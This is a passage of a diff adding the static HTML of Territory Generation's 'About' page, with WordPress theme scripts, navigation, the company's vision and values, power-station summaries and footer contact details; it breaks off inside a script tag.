+        LoadModernizr: "1",
+        stickyCustomOffset: {
+          _initial: 0,
+          _scrolling: 0,
+          options: { _static: true, _element: "" },
+        },
+        stickyHeader: "1",
+        dropdowntoViewport: "",
+        timerOnScrollAllBrowsers: "1",
+        extLinksStyle: "",
+        extLinksTargetExt: "",
+        extLinksSkipSelectors: { classes: ["btn", "button"], ids: [] },
+        dropcapEnabled: "",
+        dropcapWhere: { post: "", page: "" },
+        dropcapMinWords: "50",
+        dropcapSkipSelectors: {
+          tags: [
+            "IMG",
+            "IFRAME",
+            "H1",
+            "H2",
+            "H3",
+            "H4",
+            "H5",
+            "H6",
+            "BLOCKQUOTE",
+            "UL",
+            "OL",
+          ],
+          classes: ["btn", "tc-placeholder-wrap"],
+          id: [],
+        },
+        imgSmartLoadEnabled: "1",
+        imgSmartLoadOpts: {
+          parentSelectors: [
+            ".article-container",
+            ".__before_main_wrapper",
+            ".widget-front",
+          ],
+          opts: { excludeImg: [".tc-holder-img"] },
+        },
+        imgSmartLoadsForSliders: "1",
+        goldenRatio: "1.618",
+        gridGoldenRatioLimit: "350",
+        isSecondMenuEnabled: "",
+        secondMenuRespSet: "in-sn-before",
+        isParallaxOn: "1",
+        parallaxRatio: "0.55",
+        pluginCompats: [],
+        adminAjaxUrl: "/wp-admin/admin-ajax.php",
+        ajaxUrl: "/?czrajax=1",
+        frontNonce: { id: "CZRFrontNonce", handle: "c5d245cdd2" },
+        isDevMode: "",
+        isModernStyle: "",
+        i18n: { "Permanently dismiss": "Permanently dismiss" },
+        version: "2.4.27",
+        frontNotifications: {
+          styleSwitcher: {
+            enabled: false,
+            content: "",
+            dismissAction: "dismiss_style_switcher_note_front",
+            ajaxUrl: "/wp-admin/admin-ajax.php",
+          },
+        },
+      };
+      //# sourceURL=tc-scripts-js-extra
+    </script>
+    <script
+      id="tc-scripts-js"
+      src="/wp-content/themes/customizr-pro/inc/assets/js/tc-scripts.min.js?ver=2.4.27"
+    ></script>
+    <link
+      rel="EditURI"
+      type="application/rsd+xml"
+      title="RSD"
+      href="/xmlrpc.php?rsd"
+    />
+    <meta name="generator" content="WordPress 7.1.3" />
+    <link rel="canonical" href="/about-us/" />
+    <link rel="shortlink" href="/?p=91" />
+    <meta
+      name="ssp-config-path"
+      content="/wp-content/uploads/simply-static/configs/"
+    />
+    <meta name="ssp-config-version" content="1792554034" />
+    <meta name="ssp-origin-url" content="/" />
+
+    <link
+      rel="icon"
+      href="/wp-content/uploads/2026/07/cropped-cropped-favicon-584777ddv1_site_icon-1-1-5856718ev1_site_icon-256x256-1-32x32.png"
+      sizes="32x32"
+    />
+    <link
+      rel="icon"
+      href="/wp-content/uploads/2026/07/cropped-cropped-favicon-584777ddv1_site_icon-1-1-5856718ev1_site_icon-256x256-1-192x192.png"
+      sizes="192x192"
+    />
+    <link
+      rel="apple-touch-icon"
+      href="/wp-content/uploads/2026/07/cropped-cropped-favicon-584777ddv1_site_icon-1-1-5856718ev1_site_icon-256x256-1-180x180.png"
+    />
+    <meta
+      name="msapplication-TileImage"
+      content="/wp-content/uploads/2026/07/cropped-cropped-favicon-584777ddv1_site_icon-1-1-5856718ev1_site_icon-256x256-1-270x270.png"
+    />
+    <link
+      rel="preload"
+      href="/wp-content/uploads/2026/08/tgenlogo300x120.png"
+      as="image"
+      fetchpriority="high"
+    />
+    <link
+      rel="preload"
+      fetchpriority="high"
+      href="/wp-content/uploads/themify-concate/1163522173/themify-177466948.css"
+      as="style"
+    />
+    <link
+      fetchpriority="high"
+      id="themify_concate-css"
+      rel="stylesheet"
+      href="/wp-content/uploads/themify-concate/1163522173/themify-177466948.css"
+    />
+    <link rel="dns-prefetch" href="https://fonts.gstatic.com/" />
+    <style id="tf-sv-root-vars">
+      :root {
+        --blue: #4d7de1;
+        --brown: #a35004;
+        --gray: #989797;
+        --green: #4aab10;
+        --light-blue: #bdd9fd;
+        --light-green: #9bd611;
+        --light-purple: #c1bafd;
+        --orange: #ff9600;
+        --pink: #feb4e4;
+        --purple: #7a6bf8;
+        --red: #e8311f;
+        --yellow: #fff06c;
+      }
+    </style>
+    <style id="tf-sv-root-vars">
+      :root {
+        --blue: #4d7de1;
+        --brown: #a35004;
+        --gray: #989797;
+        --green: #4aab10;
+        --light-blue: #bdd9fd;
+        --light-green: #9bd611;
+        --light-purple: #c1bafd;
+        --orange: #ff9600;
+        --pink: #feb4e4;
+        --purple: #7a6bf8;
+        --red: #e8311f;
+        --yellow: #fff06c;
+      }
+    </style>
+    <link
+      rel="preconnect"
+      href="https://territorygeneration.com.au"
+      crossorigin=""
+    />
+    <link rel="dns-prefetch" href="https://territorygeneration.com.au" />
+  </head>
+
+  <body
+    class="wp-singular page-template-default page page-id-91 page-parent wp-custom-logo wp-embed-responsive wp-theme-customizr-pro tc-fade-hover-links tc-no-sidebar tc-center-images skin-orange customizr-pro-2-4-27 tc-sticky-header sticky-disabled tc-transparent-on-scroll no-navbar tc-regular-menu tb_animation_on tc-sticky-footer"
+  >
+    <svg id="tf_svg" style="display: none"><defs></defs></svg>
+    <script></script>
+    <a class="screen-reader-text skip-link" href="#content">Skip to content</a>
+
+    <div id="tc-page-wrap" class="">
+      <header
+        class="tc-header clearfix row-fluid tc-tagline-off tc-title-logo-on tc-shrink-on tc-menu-on logo-left tc-second-menu-in-sn-before-when-mobile"
+      >
+        <div class="brand span3 pull-left">
+          <a
+            class="site-logo"
+            href="/"
+            aria-label="Territory Generation | Powering the NT"
+            ><img
+              data-tf-not-load="1"
+              fetchpriority="high"
+              loading="auto"
+              decoding="auto"
+              src="/wp-content/uploads/2026/08/tgenlogo300x120.png"
+              alt="Back Home"
+              width="300"
+              height="116"
+              style="max-width: 250px; max-height: 100px"
+              data-no-retina
+              class="attachment-4617"
+          /></a>
+        </div>
+        <!-- brand span3 -->
+
+        <div class="container outside">
+          <h2 class="site-description">Powering the NT</h2>
+        </div>
+        <div
+          class="navbar-wrapper clearfix span9 tc-submenu-fade tc-submenu-move tc-open-on-hover pull-menu-right"
+        >
+          <div class="navbar resp">
+            <div class="navbar-inner" role="navigation">
+              <div class="row-fluid">
+                <div class="social-block span5">
+                  <div class="social-links">
+                    <a
+                      rel="nofollow noopener noreferrer"
+                      class="social-icon icon-mail"
+                      title="Get in touch"
+                      aria-label="Get in touch"
+                      href="https://territorygeneration.com.au/get-in-touch/"
+                      target="_blank"
+                      ><i class="fas fa-envelope"></i></a
+                    ><a
+                      rel="nofollow noopener noreferrer"
+                      class="social-icon icon-linkedin"
+                      title="Follow us on Linkedin"
+                      aria-label="Follow us on Linkedin"
+                      href="https://www.linkedin.com/company/territory-generation"
+                      target="_blank"
+                      ><i class="fab fa-linkedin"></i
+                    ></a>
+                  </div>
+                </div>
+                <h2 class="span7 inside site-description">Powering the NT</h2>
+                <div class="nav-collapse collapse tc-hover-menu-wrapper">
+                  <div class="menu-custom-menu-container">
+                    <ul id="menu-custom-menu-2" class="nav tc-hover-menu">
+                      <li
+                        class="menu-item menu-item-type-post_type menu-item-object-page current-menu-item page_item page-item-91 current_page_item menu-item-has-children dropdown menu-item-4463"
+                      >
+                        <a href="/about-us/" aria-current="page"
+                          >About <strong class="caret"></strong
+                        ></a>
+                        <ul class="dropdown-menu">
+                          <li
+                            class="menu-item menu-item-type-post_type menu-item-object-page menu-item-4464"
+                          >
+                            <a href="/about-us/management/">Leadership</a>
+                          </li>
+                          <li
+                            class="menu-item menu-item-type-post_type menu-item-object-page menu-item-4465"
+                          >
+                            <a href="/about-us/our-power-stations/"
+                              >Our power stations</a
+                            >
+                          </li>
+                          <li
+                            class="menu-item menu-item-type-post_type menu-item-object-page menu-item-4466"
+                          >
+                            <a href="/about-us/our-history/">Our history</a>
+                          </li>
+                        </ul>
+                      </li>
+                      <li
+                        class="menu-item menu-item-type-post_type menu-item-object-page menu-item-4467"
+                      >
+                        <a href="/safety/">Safety and inductions</a>
+                      </li>
+                      <li
+                        class="menu-item menu-item-type-post_type menu-item-object-page menu-item-4468"
+                      >
+                        <a href="/sustainability-environment/"
+                          >Sustainability and the environment</a
+                        >
+                      </li>
+                      <li
+                        class="menu-item menu-item-type-post_type menu-item-object-page menu-item-4474"
+                      >
+                        <a href="/procurement-contracts/"
+                          >Procurement and contracts</a
+                        >
+                      </li>
+                      <li
+                        class="menu-item menu-item-type-post_type menu-item-object-page menu-item-has-children dropdown menu-item-4469"
+                      >
+                        <a href="/news-publications/"
+                          >News and publications <strong class="caret"></strong
+                        ></a>
+                        <ul class="dropdown-menu">
+                          <li
+                            class="menu-item menu-item-type-post_type menu-item-object-page menu-item-4470"
+                          >
+                            <a href="/news-publications/news/">Latest news</a>
+                          </li>
+                          <li
+                            class="menu-item menu-item-type-post_type menu-item-object-page menu-item-4471"
+                          >
+                            <a href="/news-publications/corporate-publications/"
+                              >Corporate publications</a
+                            >
+                          </li>
+                        </ul>
+                      </li>
+                      <li
+                        class="menu-item menu-item-type-post_type menu-item-object-page menu-item-4472"
+                      >
+                        <a href="/employment/">Employment</a>
+                      </li>
+                      <li
+                        class="menu-item menu-item-type-post_type menu-item-object-page menu-item-4473"
+                      >
+                        <a href="/get-in-touch/">Contact</a>
+                      </li>
+                    </ul>
+                  </div>
+                </div>
+                <div class="btn-toggle-nav pull-right">
+                  <button
+                    type="button"
+                    class="btn menu-btn"
+                    data-toggle="collapse"
+                    data-target=".nav-collapse"
+                    title="Open the menu"
+                    aria-label="Open the menu"
+                  >
+                    <span class="icon-bar"></span><span class="icon-bar"></span
+                    ><span class="icon-bar"></span>
+                  </button>
+                </div>
+              </div>
+              <!-- /.row-fluid -->
+            </div>
+            <!-- /.navbar-inner -->
+          </div>
+          <!-- /.navbar resp -->
+        </div>
+        <!-- /.navbar-wrapper -->
+      </header>
+      <div
+        id="tc-reset-margin-top"
+        class="container-fluid"
+        style="margin-top: 103px"
+      ></div>
+      <div id="main-wrapper" class="container">
+        <div class="tc-hot-crumble container" role="navigation">
+          <div class="row">
+            <div class="span12">
+              <div class="breadcrumb-trail breadcrumbs">
+                <span class="trail-begin"
+                  ><a
+                    href="/"
+                    title="Territory Generation"
+                    rel="home"
+                    class="trail-begin"
+                    >Home</a
+                  ></span
+                >
+                <span class="sep">»</span> <span class="trail-end">About</span>
+              </div>
+            </div>
+          </div>
+        </div>
+        <div class="container" role="main">
+          <div class="row column-content-wrapper">
+            <div id="content" class="span12 article-container tc-gallery-style">
+              <article
+                id="page-91"
+                class="row-fluid post-91 page type-page status-publish has-post-thumbnail czr-hentry"
+              >
+                <header class="entry-header">
+                  <h1 class="entry-title">About</h1>
+                  <hr class="featurette-divider __before_content" />
+                </header>
+
+                <div class="entry-content">
+                  <p>
+                    Territory Generation is the Northern Territory’s trusted and
+                    respected energy services business and largest wholesale
+                    electricity generator. We own and operate
+                    <a
+                      href="https://territorygeneration.com.au/home/our-power-stations/"
+                      target="_blank"
+                      rel="noopener"
+                      >8 power stations</a
+                    >, delivering reliable electricity and essential system
+                    services to support the Territory’s major population
+                    centres. Our energy mix includes gas, diesel, solar,
+                    bio-fuel, and battery energy storage technologies. We supply
+                    wholesale electricity, capacity to meet load demand, and
+                    essential system services such as frequency and voltage
+                    control, network support, and black start services.
+                    Territory Generation is committed to transitioning our fleet
+                    to support the Northern Territory Government’s energy
+                    objectives. We are focused on advancing innovative energy
+                    solutions reliably and at lowest cost to power the
+                    Territory’s future.
+                  </p>
+                  <p>
+                    Territory Generation was formerly an operational business
+                    unit of the Power and Water Corporation. As part of reforms
+                    announced by the Northern Territory Government in December
+                    2013, Territory Generation underwent structural separation
+                    from Power and Water Corporation, forming a separate
+                    Government Owned Corporation on 1 July 2014.
+                  </p>
+                  <div class="content-left-col">
+                    <div id="content_div_40861">
+                      <h2>Our vision</h2>
+                      <p>
+                        <strong
+                          >To be the Northern Territory’s trusted energy
+                          services business.</strong
+                        >
+                      </p>
+                      <p>
+                        These words have been carefully chosen, and for us they
+                        mean:
+                      </p>
+                      <ul>
+                        <li>safety is at the core of everything we do</li>
+                        <li>
+                          we are known for being reliable, available and
+                          responsible
+                        </li>
+                        <li>
+                          we advance the Northern Territory Government’s energy
+                          policies
+                        </li>
+                        <li>
+                          we are recognised for technical excellence for energy
+                          and services in the Territory
+                        </li>
+                        <li>
+                          we pursue sustainable growth by improving the value of
+                          energy services
+                        </li>
+                        <li>we are an employer of choice.</li>
+                      </ul>
+                      <h2>Our business purpose</h2>
+                      <p>We safely, reliably and sustainably provide:</p>
+                      <ul>
+                        <li>energy</li>
+                        <li>essential system services</li>
+                        <li>energy security</li>
+                      </ul>
+                      <h2>Our services and products</h2>
+                      <ul>
+                        <li>
+                          Energy: Load-following energy production, Other energy
+                          products.
+                        </li>
+                        <li>
+                          Essential system services:
+                          <ul>
+                            <li>
+                              Ancillary services (voltage, frequency and black
+                              start services).
+                            </li>
+                            <li>
+                              Network support services (inertia, system
+                              strength, localised generation capacity).
+                            </li>
+                          </ul>
+                        </li>
+                        <li>
+                          Generator of last resort services: Reliable capacity
+                          to meet peak demand, liquid fuel capability.
+                        </li>
+                        <li>
+                          Other services: Solar firming, Grid support during
+                          generation commissioning, Project management,
+                          Operations and maintenance.
+                        </li>
+                      </ul>
+                    </div>
+                    <h2>Our FIRST values</h2>
+                    <ul>
+                      <li>
+                        Focus: We focus our efforts on delivering safe,
+                        reliability and cost-efficiency operation we are all
+                        proud to be a part of.
+                      </li>
+                      <li>
+                        Integrity: We are open and honest with our words and
+                        actions: “to do and say the right thing”.
+                      </li>
+                      <li>
+                        Respect: We show respect our teammates, the environment,
+                        and the communities in which we work.
+                      </li>
+                      <li>
+                        Safety: We conduct our business and our roles with a
+                        strong focus on avoiding injury to our people or damage
+                        to assets and the environment. Safety is not negotiable.
+                      </li>
+                      <li>
+                        Teamwork: We are one team with aligned goals working
+                        together to achieve Territory Generation’s vision.
+                      </li>
+                    </ul>
+                    <p> </p>
+                    <div id="content_div_40861">
+                      <div class="pt-cv-wrapper">
+                        <div
+                          class="pt-cv-view pt-cv-blockgrid iscvblock iscvhybrid grid1 layout1"
+                          id="pt-cv-view-e009490ax8"
+                        >
+                          <div
+                            data-id="pt-cv-page-1"
+                            class="pt-cv-page"
+                            data-cvc="3"
+                          >
+                            <div
+                              class="pt-cv-content-item pt-cv-1-col"
+                              data-pid="87"
+                            >
+                              <div class="pt-cv-thumb-wrapper">
+                                <a
+                                  href="/about-us/our-history/"
+                                  class="_self pt-cv-href-thumbnail pt-cv-thumb-default cvplbd"
+                                  target="_self"
+                                  ><img
+                                    decoding="async"
+                                    width="300"
+                                    height="232"
+                                    src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7"
+                                    data-src="/wp-content/uploads/2016/12/Stokes-Hill-power-station-switchboard-300x232.jpg"
+                                    class="pt-cv-thumbnail"
+                                    alt="old photo of Stokes Hill power station switchboard"
+                                    data-srcset="/wp-content/uploads/2016/12/Stokes-Hill-power-station-switchboard-300x232.jpg 300w, /wp-content/uploads/2016/12/Stokes-Hill-power-station-switchboard.jpg 600w"
+                                    data-sizes="(max-width: 300px) 100vw, 300px"
+                                /></a>
+                              </div>
+                              <div class="pt-cv-taxoterm above_title"></div>
+                              <h4 class="pt-cv-title">
+                                <a
+                                  href="/about-us/our-history/"
+                                  class="_self cvplbd"
+                                  target="_self"
+                                  >Our history</a
+                                >
+                              </h4>
+                              <div class="pt-cv-content">
+                                The first Northern Territory power stations were
+                                built in 1934 in Darwin and 1937 in Alice
+                                Springs, well before the ...<br />
+                                <div class="pt-cv-rmwrap">
+                                  <a
+                                    href="/about-us/our-history/"
+                                    class="_self pt-cv-readmore btn btn-success cvplbd"
+                                    target="_self"
+                                    >Read More</a
+                                  >
+                                </div>
+                              </div>
+                            </div>
+                            <div
+                              class="pt-cv-content-item pt-cv-1-col"
+                              data-pid="85"
+                            >
+                              <div class="pt-cv-thumb-wrapper">
+                                <a
+                                  href="/about-us/management/"
+                                  class="_self pt-cv-href-thumbnail pt-cv-thumb-default cvplbd"
+                                  target="_self"
+                                  ><img
+                                    decoding="async"
+                                    width="300"
+                                    height="300"
+                                    src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7"
+                                    data-src="/wp-content/uploads/2026/01/Michelle-Shepherd-portrait-square-e1790726955574-300x300.jpg"
+                                    class="pt-cv-thumbnail"
+                                    alt="Leadership"
+                                    data-srcset="/wp-content/uploads/2026/01/Michelle-Shepherd-portrait-square-e1790726955574-300x300.jpg 300w, /wp-content/uploads/2026/01/Michelle-Shepherd-portrait-square-e1790726955574-1024x1024.jpg 1024w, /wp-content/uploads/2026/01/Michelle-Shepherd-portrait-square-e1790726955574-150x150.jpg 150w, /wp-content/uploads/2026/01/Michelle-Shepherd-portrait-square-e1790726955574-768x768.jpg 768w, /wp-content/uploads/2026/01/Michelle-Shepherd-portrait-square-e1790726955574.jpg 1240w"
+                                    data-sizes="(max-width: 300px) 100vw, 300px"
+                                /></a>
+                              </div>
+                              <div class="pt-cv-taxoterm above_title"></div>
+                              <h4 class="pt-cv-title">
+                                <a
+                                  href="/about-us/management/"
+                                  class="_self cvplbd"
+                                  target="_self"
+                                  >Leadership</a
+                                >
+                              </h4>
+                              <div class="pt-cv-content">
+                                Territory Generation is a government owned
+                                corporation with a shareholding Minister and a
+                                portfolio Minister. The Hon William (Bill) Yan
+                                ...<br />
+                                <div class="pt-cv-rmwrap">
+                                  <a
+                                    href="/about-us/management/"
+                                    class="_self pt-cv-readmore btn btn-success cvplbd"
+                                    target="_self"
+                                    >Read More</a
+                                  >
+                                </div>
+                              </div>
+                            </div>
+                            <div
+                              class="pt-cv-content-item pt-cv-1-col"
+                              data-pid="13"
+                            >
+                              <div class="pt-cv-thumb-wrapper">
+                                <a
+                                  href="/about-us/our-power-stations/"
+                                  class="_self pt-cv-href-thumbnail pt-cv-thumb-default cvplbd"
+                                  target="_self"
+                                  ><img
+                                    decoding="async"
+                                    width="300"
+                                    height="200"
+                                    src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7"
+                                    data-src="/wp-content/uploads/2022/09/CIPS_8726-300x200.jpg"
+                                    class="pt-cv-thumbnail"
+                                    alt="Channel Island units C8 and C9"
+                                    data-srcset="/wp-content/uploads/2022/09/CIPS_8726-300x200.jpg 300w, /wp-content/uploads/2022/09/CIPS_8726-1024x683.jpg 1024w, /wp-content/uploads/2022/09/CIPS_8726-768x512.jpg 768w, /wp-content/uploads/2022/09/CIPS_8726.jpg 1299w"
+                                    data-sizes="(max-width: 300px) 100vw, 300px"
+                                /></a>
+                              </div>
+                              <div class="pt-cv-taxoterm above_title"></div>
+                              <h4 class="pt-cv-title">
+                                <a
+                                  href="/about-us/our-power-stations/"
+                                  class="_self cvplbd"
+                                  target="_self"
+                                  >Our power stations</a
+                                >
+                              </h4>
+                              <div class="pt-cv-content">
+                                Territory Generation is the largest wholesale
+                                electricity producer in the Northern Territory.
+                                We own 636.9 MW of installed capacity and ...<br />
+                                <div class="pt-cv-rmwrap">
+                                  <a
+                                    href="/about-us/our-power-stations/"
+                                    class="_self pt-cv-readmore btn btn-success cvplbd"
+                                    target="_self"
+                                    >Read More</a
+                                  >
+                                </div>
+                              </div>
+                            </div>
+                          </div>
+                        </div>
+                      </div>
+                      <style type="text/css" id="pt-cv-inline-style-3bbc501h0u">
+                        #pt-cv-view-e009490ax8
+                          .pt-cv-thumb-wrapper:not(.miniwrap) {
+                        }
+                        #pt-cv-view-e009490ax8
+                          .pt-cv-thumbnail:not(.pt-cv-thumbnailsm) {
+                          height: 250px;
+                        }
+                        #pt-cv-view-e009490ax8 > .pt-cv-page {
+                          grid-template-columns: repeat(3, 1fr);
+                          grid-gap: 15px;
+                        }
+                        @media all and (max-width: 1024px) {
+                          #pt-cv-view-e009490ax8 > .pt-cv-page {
+                            grid-template-columns: repeat(1, 1fr);
+                          }
+                        }
+                        @media all and (max-width: 767px) {
+                          #pt-cv-view-e009490ax8 > .pt-cv-page {
+                            grid-template-columns: repeat(1, 1fr);
+                          }
+                        }
+                      </style>
+                      <style type="text/css" id="pt-cv-inline-style-146b8c8t51">
+                        #pt-cv-view-e009490ax8 .pt-cv-title a,
+                        #pt-cv-view-e009490ax8 .panel-title {
+                          font-weight: 600 !important;
+                        }
+                        #pt-cv-view-e009490ax8 .pt-cv-readmore {
+                          color: #ffffff !important;
+                          background-color: #00aeef !important;
+                        }
+                        #pt-cv-view-e009490ax8 .pt-cv-readmore:hover {
+                          color: #ffffff !important;
+                          background-color: #00aeef !important;
+                        }
+                      </style>
+                    </div>
+                  </div>
+                  <div id="footer-links"> </div>
+
+                  <!-- wp:themify-builder/canvas /-->
+                </div>
+              </article>
+
+              <hr class="featurette-divider tc-mobile-separator" />
+            </div>
+            <!--.article-container -->
+          </div>
+          <!--.row -->
+        </div>
+        <!-- .container role: main -->
+
+        <div id="tc-push-footer"></div>
+      </div>
+      <!-- //#main-wrapper -->
+
+      <!-- FOOTER -->
+      <footer id="footer" class="">
+        <div class="container footer-widgets">
+          <div class="row widget-area" role="complementary">
+            <div id="footer_one" class="span4">
+              <aside id="block-23" class="widget widget_block">
+                <h1
+                  class="wp-block-heading has-text-align-center has-medium-font-size"
+                >
+                  About Us
+                </h1>
+              </aside>
+              <aside id="block-19" class="widget widget_block widget_text">
+                <p
+                  class="has-text-align-center has-small-font-size wp-block-paragraph"
+                >
+                  <strong>Hours</strong>: 8am - 4.30pm, Monday to Friday
+                  (excluding NT public holidays)<br /><strong
+                    >Switchboard</strong
+                  >: 08 7979 2500<br /><strong>Corporate office</strong>:
+                  Berrimah Business Park, Building 3 Level 2 - 631 Stuart
+                  Highway, Berrimah NT 0828
+                </p>
+              </aside>
+            </div>
+            <!-- .{$key}_widget_class -->
+
+            <div id="footer_two" class="span4">
+              <aside id="block-26" class="widget widget_block">
+                <h1
+                  class="wp-block-heading has-text-align-center has-medium-font-size"
+                >
+                  Acknowledgment of Country
+                </h1>
+              </aside>
+              <aside id="block-27" class="widget widget_block widget_text">
+                <p
+                  class="has-text-align-center has-small-font-size wp-block-paragraph"
+                >
+                  Territory Generation acknowledges the Traditional Custodians
+                  of the land, waters and culture. We pay respect to the Elders
+                  of the community and extend that respect to their descendants,
+                  past and present.
+                </p>
+              </aside>
+            </div>
+            <!-- .{$key}_widget_class -->
+
+            <div id="footer_three" class="span4">
+              <aside id="block-31" class="widget widget_block">
+                <h3
+                  class="wp-block-heading has-text-align-left has-medium-font-size"
+                >
+                  Search this website
+                </h3>
+              </aside>
+              <aside id="block-29" class="widget widget_block widget_search">
+                <form
+                  role="search"
+                  method="get"
+                  action="https://territorygeneration.com.au/"
+                  class="wp-block-search__no-button wp-block-search"
+                >
+                  <label
+                    class="wp-block-search__label screen-reader-text"
+                    for="wp-block-search__input-1"
+                    >Search this website</label
+                  >
+                  <div
+                    class="wp-block-search__inside-wrapper"
+                    style="width: 100%"
+                  >
+                    <input
+                      class="wp-block-search__input has-medium-font-size"
+                      id="wp-block-search__input-1"
+                      placeholder=""
+                      value=""
+                      type="search"
+                      name="s"
+                      required
+                    />
+                  </div>
+                </form>
+              </aside>
+            </div>
+            <!-- .{$key}_widget_class -->
+          </div>
+          <!-- .row.widget-area -->
+        </div>
+        <!--.footer-widgets -->
+        <div class="colophon">
+          <div class="container">
+            <div class="row-fluid">
+              <div class="span3 social-block pull-left">
+                <span class="social-links"
+                  ><a
+                    rel="nofollow noopener noreferrer"
+                    class="social-icon icon-mail"
+                    title="Get in touch"
+                    aria-label="Get in touch"
+                    href="https://territorygeneration.com.au/get-in-touch/"
+                    target="_blank"
+                    ><i class="fas fa-envelope"></i></a
+                  ><a
+                    rel="nofollow noopener noreferrer"
+                    class="social-icon icon-linkedin"
+                    title="Follow us on Linkedin"
+                    aria-label="Follow us on Linkedin"
+                    href="https://www.linkedin.com/company/territory-generation"
+                    target="_blank"
+                    ><i class="fab fa-linkedin"></i></a
+                ></span>
+              </div>
+              <div class="span8 credits">
+                <p>
+                  <a href="/disclaimer">Disclaimer and copyright</a>&nbsp;&nbsp;
+                  | &nbsp;&nbsp;<a href="/privacy">Privacy</a>&nbsp;&nbsp; |
+                  &nbsp;&nbsp;<a href="/modern-slavery-statement"
+                    >Modern slavery statement</a
+                  >&nbsp;&nbsp; | &nbsp;&nbsp;<a
+                    href=" https://outlook.office.com/mail/"
+                    >Webmail</a
+                  >&nbsp;&nbsp;&nbsp; | &nbsp;&nbsp;<a
+                    href=" https://accessntg.nt.gov.au/my.policy"
+                    >Staff Access</a
+                  >
+                  | &nbsp;&nbsp;<a
+                    href=" http://territorygeneration.com.au/dispute-resolution/"
+                    >Dispute resolution</a
+                  >
+                </p>
+              </div>
+            </div>
+            <!-- .row-fluid -->
+          </div>
+          <!-- .container -->
+        </div>
+        <!-- .colophon -->
+      </footer>
+    </div>
+    <!-- //#tc-page-wrapper -->
+    <script
+      data-cfasync="false"
+      src="/cdn-cgi/scripts/5c5dd728/cloudflare-static/email-decode.min.js"
+    ></script>
+    <script type="speculationrules">
+      {
+        "prefetch": [
+          {
+            "source": "document",
+            "where": {
+              "and": [
+                { "href_matches": "/*" },
+                {
+                  "not": {
+                    "href_matches": [
+                      "/wp-*.php",
+                      "/wp-admin/*",
+                      "/wp-content/uploads/*",
+                      "/wp-content/*",
+                      "/wp-content/plugins/*",
+                      "/wp-content/themes/customizr-pro/*",
+                      "/*\\?(.+)"
+                    ]
+                  }
+                },
+                { "not": { "selector_matches": "a[rel~=\"nofollow\"]" } },
+                {
+                  "not": { "selector_matches": ".no-prefetch, .no-prefetch a" }
+                }
+              ]
+            },
+            "eagerness": "conservative"
+          }
+        ]
+      }
+    </script>
+    <span class="ssp-id" style="display: none">91</span>
+    <script id="wfc-front-localized">
+      var wfcFrontParams = {
+        effectsAndIconsSelectorCandidates: [],
+        wfcOptions: null,
+      };
+    </script>
+    <script id="wfc-front-script">
+      !(function () {
+        var e = wfcFrontParams.effectsAndIconsSelectorCandidates;
+        var o,
+          t,
+          c,
+          r,
+          i =
+            ((r = {}),
+            (o = navigator.userAgent.toLowerCase()),
+            (c = {
+              browser:
+                (t =
+                  /(chrome)[ /]([\w.]+)/.exec(o) ||
+                  /(webkit)[ /]([\w.]+)/.exec(o) ||
+                  /(opera)(?:.*version|)[ /]([\w.]+)/.exec(o) ||
+                  /(msie) ([\w.]+)/.exec(o) ||
+                  (o.indexOf("compatible") < 0 &&
+                    /(mozilla)(?:.*? rv:([\w.]+)|)/.exec(o)) ||
+                  [])[1] || "",
+              version: t[2] || "0",
+            }).browser && ((r[c.browser] = !0), (r.version = c.version)),
+            r.chrome ? (r.webkit = !0) : r.webkit && (r.safari = !0),
+            r),
+          s = "",
+          a = 0;
+        for (var n in i) a > 0 || ((s = n), a++);
+        var f = document.querySelectorAll("body");
+        f && f[0] && f[0].classList.add(s || "");
+        try {
+          !(function () {
+            for (var o in e) {
+              var t = e[o];
+              if (t.static_effect) {
+                if ("inset" == t.static_effect && !0 === i.mozilla) continue;
+                var c = document.querySelectorAll(t.static_effect_selector);
+                c &&
+                  c.forEach(function (e, o) {
+                    e.classList.add("font-effect-" + t.static_effect);
+                  });
+              }
+            }
+          })();
+        } catch (e) {
+          window.console &&
+            console.log &&
+            console.log("Font customizer error => could not apply effects", e);
+        }
+      })();
+    </script>
+    <!--googleoff:all-->
+    <!--noindex-->
+    <!--noptimize-->
+    <script
+      id="tf_vars"
+      data-no-optimize="1"
+      data-noptimize="1"
+      data-no-minify="1"
+      data-cfasync="false"
+      defer="defer"
